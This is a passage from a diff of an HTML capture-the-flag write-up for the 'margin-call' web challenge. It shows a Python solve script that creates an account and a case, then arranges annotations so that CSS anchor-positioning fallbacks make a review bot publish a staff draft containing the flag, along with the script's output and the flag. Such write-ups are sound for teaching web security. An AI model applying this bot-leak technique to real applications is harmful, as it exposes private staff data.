+    <span class="n">r</span> <span class="o">=</span> <span class="n">SESSION</span><span class="o">.</span><span class="n">post</span><span class="p">(</span><span class="n">BASE</span> <span class="o">+</span> <span class="n">path</span><span class="p">,</span> <span class="n">data</span><span class="o">=</span><span class="n">data</span><span class="p">,</span> <span class="n">timeout</span><span class="o">=</span><span class="mi">20</span><span class="p">,</span> <span class="n">allow_redirects</span><span class="o">=</span><span class="n">allow_redirects</span><span class="p">)</span>
+    <span class="k">return</span> <span class="n">r</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">main</span><span class="p">():</span>
+    <span class="n">username</span> <span class="o">=</span> <span class="s2">&quot;k_&quot;</span> <span class="o">+</span> <span class="n">secrets</span><span class="o">.</span><span class="n">token_hex</span><span class="p">(</span><span class="mi">5</span><span class="p">)</span>
+    <span class="n">password</span> <span class="o">=</span> <span class="s2">&quot;M4rginCall-&quot;</span> <span class="o">+</span> <span class="n">secrets</span><span class="o">.</span><span class="n">token_hex</span><span class="p">(</span><span class="mi">8</span><span class="p">)</span>
+    <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;[*] Compte client : </span><span class="si">{</span><span class="n">username</span><span class="si">}</span><span class="s2">&quot;</span><span class="p">)</span>
+
+    <span class="n">html</span> <span class="o">=</span> <span class="n">get</span><span class="p">(</span><span class="s2">&quot;/register&quot;</span><span class="p">)</span><span class="o">.</span><span class="n">text</span>
+    <span class="n">post</span><span class="p">(</span><span class="s2">&quot;/register&quot;</span><span class="p">,</span> <span class="p">{</span><span class="s2">&quot;username&quot;</span><span class="p">:</span> <span class="n">username</span><span class="p">,</span> <span class="s2">&quot;password&quot;</span><span class="p">:</span> <span class="n">password</span><span class="p">,</span> <span class="s2">&quot;token&quot;</span><span class="p">:</span> <span class="n">token_from</span><span class="p">(</span><span class="n">html</span><span class="p">)})</span>
+
+    <span class="n">html</span> <span class="o">=</span> <span class="n">get</span><span class="p">(</span><span class="s2">&quot;/cases/new&quot;</span><span class="p">)</span><span class="o">.</span><span class="n">text</span>
+    <span class="n">r</span> <span class="o">=</span> <span class="n">post</span><span class="p">(</span><span class="s2">&quot;/cases/new&quot;</span><span class="p">,</span> <span class="p">{</span>
+        <span class="s2">&quot;subject&quot;</span><span class="p">:</span> <span class="s2">&quot;Localization review&quot;</span><span class="p">,</span>
+        <span class="s2">&quot;source_lang&quot;</span><span class="p">:</span> <span class="s2">&quot;en&quot;</span><span class="p">,</span>
+        <span class="s2">&quot;target_lang&quot;</span><span class="p">:</span> <span class="s2">&quot;fr&quot;</span><span class="p">,</span>
+        <span class="s2">&quot;brief&quot;</span><span class="p">:</span> <span class="s2">&quot;Please review the terminology and context of this localization case.&quot;</span><span class="p">,</span>
+        <span class="s2">&quot;token&quot;</span><span class="p">:</span> <span class="n">token_from</span><span class="p">(</span><span class="n">html</span><span class="p">),</span>
+    <span class="p">},</span> <span class="n">allow_redirects</span><span class="o">=</span><span class="kc">True</span><span class="p">)</span>
+    <span class="n">m</span> <span class="o">=</span> <span class="n">re</span><span class="o">.</span><span class="n">search</span><span class="p">(</span><span class="sa">r</span><span class="s2">&quot;/cases/(\d+)&quot;</span><span class="p">,</span> <span class="n">r</span><span class="o">.</span><span class="n">url</span><span class="p">)</span>
+    <span class="k">if</span> <span class="ow">not</span> <span class="n">m</span><span class="p">:</span>
+        <span class="k">raise</span> <span class="ne">RuntimeError</span><span class="p">(</span><span class="s2">&quot;Impossible de déterminer l&#39;id du cas&quot;</span><span class="p">)</span>
+    <span class="n">case_id</span> <span class="o">=</span> <span class="nb">int</span><span class="p">(</span><span class="n">m</span><span class="o">.</span><span class="n">group</span><span class="p">(</span><span class="mi">1</span><span class="p">))</span>
+    <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;[*] Cas créé : #</span><span class="si">{</span><span class="n">case_id</span><span class="si">}</span><span class="s2">&quot;</span><span class="p">)</span>
+
+    <span class="c1"># Ordre important pour la grille CSS (grid-auto-flow: row dense) :</span>
+    <span class="c1">#   1) terminology (1 colonne) -&gt; row1 col1</span>
+    <span class="c1">#   2..5) source (2 colonnes) -&gt; rangées suivantes</span>
+    <span class="c1">#   6) context (1 colonne) -&gt; grâce au dense, remplit row1 col2 !</span>
+    <span class="c1"># Le dernier .context-pin (dernier dans le DOM) se retrouve alors tout en</span>
+    <span class="c1"># haut (y ~ 121 &lt; 166 = hauteur du tray), ce qui force le fallback flip-block.</span>
+    <span class="c1"># Le dernier titre est en arabe : l&#39;attribut dir=&quot;auto&quot; du &lt;header&gt; passe en</span>
+    <span class="c1"># RTL, la broche (.context-pin) est alors placée à DROITE de la carte</span>
+    <span class="c1"># (x ~ 915). Avec hide-scrollbars (largeur de viewport 1000), le placement</span>
+    <span class="c1"># ci-dessous à droite (x ~ 929 + 224 = 1153) déborde : flip-block seul ne</span>
+    <span class="c1"># suffit plus, il faut aussi flip-inline -&gt; fallback composite</span>
+    <span class="c1"># « flip-block flip-inline » qui déclenche la @container anchored(...).</span>
+    <span class="n">annotations</span> <span class="o">=</span> <span class="p">[</span>
+        <span class="p">(</span><span class="s2">&quot;terminology&quot;</span><span class="p">,</span> <span class="s2">&quot;Term one&quot;</span><span class="p">,</span> <span class="s2">&quot;Short excerpt.&quot;</span><span class="p">),</span>
+        <span class="p">(</span><span class="s2">&quot;source&quot;</span><span class="p">,</span> <span class="s2">&quot;Source one&quot;</span><span class="p">,</span> <span class="s2">&quot;Short excerpt.&quot;</span><span class="p">),</span>
+        <span class="p">(</span><span class="s2">&quot;source&quot;</span><span class="p">,</span> <span class="s2">&quot;Source two&quot;</span><span class="p">,</span> <span class="s2">&quot;Short excerpt.&quot;</span><span class="p">),</span>
+        <span class="p">(</span><span class="s2">&quot;source&quot;</span><span class="p">,</span> <span class="s2">&quot;Source three&quot;</span><span class="p">,</span> <span class="s2">&quot;Short excerpt.&quot;</span><span class="p">),</span>
+        <span class="p">(</span><span class="s2">&quot;source&quot;</span><span class="p">,</span> <span class="s2">&quot;Source four&quot;</span><span class="p">,</span> <span class="s2">&quot;Short excerpt.&quot;</span><span class="p">),</span>
+        <span class="p">(</span><span class="s2">&quot;context&quot;</span><span class="p">,</span> <span class="s2">&quot;نص عربي&quot;</span><span class="p">,</span> <span class="s2">&quot;Short excerpt.&quot;</span><span class="p">),</span>
+    <span class="p">]</span>
+    <span class="k">for</span> <span class="n">kind</span><span class="p">,</span> <span class="n">heading</span><span class="p">,</span> <span class="n">excerpt</span> <span class="ow">in</span> <span class="n">annotations</span><span class="p">:</span>
+        <span class="n">html</span> <span class="o">=</span> <span class="n">get</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;/cases/</span><span class="si">{</span><span class="n">case_id</span><span class="si">}</span><span class="s2">&quot;</span><span class="p">)</span><span class="o">.</span><span class="n">text</span>
+        <span class="n">post</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;/cases/</span><span class="si">{</span><span class="n">case_id</span><span class="si">}</span><span class="s2">/annotations&quot;</span><span class="p">,</span> <span class="p">{</span>
+            <span class="s2">&quot;heading&quot;</span><span class="p">:</span> <span class="n">heading</span><span class="p">,</span>
+            <span class="s2">&quot;excerpt&quot;</span><span class="p">:</span> <span class="n">excerpt</span><span class="p">,</span>
+            <span class="s2">&quot;kind&quot;</span><span class="p">:</span> <span class="n">kind</span><span class="p">,</span>
+            <span class="s2">&quot;token&quot;</span><span class="p">:</span> <span class="n">token_from</span><span class="p">(</span><span class="n">html</span><span class="p">),</span>
+        <span class="p">})</span>
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;[*] 6 annotations ajoutées (grille dense, dernière en haut à droite)&quot;</span><span class="p">)</span>
+
+    <span class="n">html</span> <span class="o">=</span> <span class="n">get</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;/cases/</span><span class="si">{</span><span class="n">case_id</span><span class="si">}</span><span class="s2">&quot;</span><span class="p">)</span><span class="o">.</span><span class="n">text</span>
+    <span class="n">post</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;/cases/</span><span class="si">{</span><span class="n">case_id</span><span class="si">}</span><span class="s2">/submit&quot;</span><span class="p">,</span> <span class="p">{</span><span class="s2">&quot;token&quot;</span><span class="p">:</span> <span class="n">token_from</span><span class="p">(</span><span class="n">html</span><span class="p">)})</span>
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;[*] Cas soumis à la file de revue ; attente du bot...&quot;</span><span class="p">)</span>
+
+    <span class="n">deadline</span> <span class="o">=</span> <span class="n">time</span><span class="o">.</span><span class="n">time</span><span class="p">()</span> <span class="o">+</span> <span class="mi">90</span>
+    <span class="k">while</span> <span class="n">time</span><span class="o">.</span><span class="n">time</span><span class="p">()</span> <span class="o">&lt;</span> <span class="n">deadline</span><span class="p">:</span>
+        <span class="n">html</span> <span class="o">=</span> <span class="n">get</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;/cases/</span><span class="si">{</span><span class="n">case_id</span><span class="si">}</span><span class="s2">&quot;</span><span class="p">)</span><span class="o">.</span><span class="n">text</span>
+        <span class="n">m</span> <span class="o">=</span> <span class="n">re</span><span class="o">.</span><span class="n">search</span><span class="p">(</span><span class="sa">r</span><span class="s2">&quot;shellmates\{[^}]+\}&quot;</span><span class="p">,</span> <span class="n">html</span><span class="p">)</span>
+        <span class="k">if</span> <span class="n">m</span><span class="p">:</span>
+            <span class="n">flag</span> <span class="o">=</span> <span class="n">m</span><span class="o">.</span><span class="n">group</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span>
+            <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;[+] Flag récupéré : </span><span class="si">{</span><span class="n">flag</span><span class="si">}</span><span class="s2">&quot;</span><span class="p">)</span>
+            <span class="k">return</span> <span class="n">flag</span>
+        <span class="n">time</span><span class="o">.</span><span class="n">sleep</span><span class="p">(</span><span class="mi">2</span><span class="p">)</span>
+
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;[-] Le flag n&#39;est pas apparu dans la conversation du client (timeout).&quot;</span><span class="p">)</span>
+    <span class="k">return</span> <span class="kc">None</span>
+
+<span class="k">if</span> <span class="vm">__name__</span> <span class="o">==</span> <span class="s2">&quot;__main__&quot;</span><span class="p">:</span>
+    <span class="n">flag</span> <span class="o">=</span> <span class="n">main</span><span class="p">()</span>
+    <span class="n">sys</span><span class="o">.</span><span class="n">exit</span><span class="p">(</span><span class="mi">0</span> <span class="k">if</span> <span class="n">flag</span> <span class="k">else</span> <span class="mi">1</span><span class="p">)</span></code></pre></div>
+<h2 id="en-against-the-remote-service">Against the remote service</h2>
+<p>We simply run:</p>
+<div class="code-block" data-lang="bash"><div class="code-head"><span class="code-lang">bash</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="nb">cd</span><span class="w"> </span>challenges/web/margin-call
+python3<span class="w"> </span>solve.py</code></pre></div>
+<p>The condensed real output looks like this:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>[*] Compte client : k_509730924b
+[*] Cas créé : #11
+[*] 6 annotations ajoutées (grille dense, dernière en haut à droite)
+[*] Cas soumis à la file de revue ; attente du bot...
+[+] Flag récupéré : shellmates{th3_m4rg1n_m4d3_th3_c4ll}</code></pre></div>
+<p>The message published by the bot is the full staff draft:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>Reviewer checklist for localization QA.
+
+Case 11: Localization review
+Internal reference: shellmates{th3_m4rg1n_m4d3_th3_c4ll}
+
+Please confirm terminology and context before replying to the client.</code></pre></div>
+<p>The flag is therefore:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>shellmates{th3_m4rg1n_m4d3_th3_c4ll}</code></pre></div>
       </div>
 
       <div class="article-end">
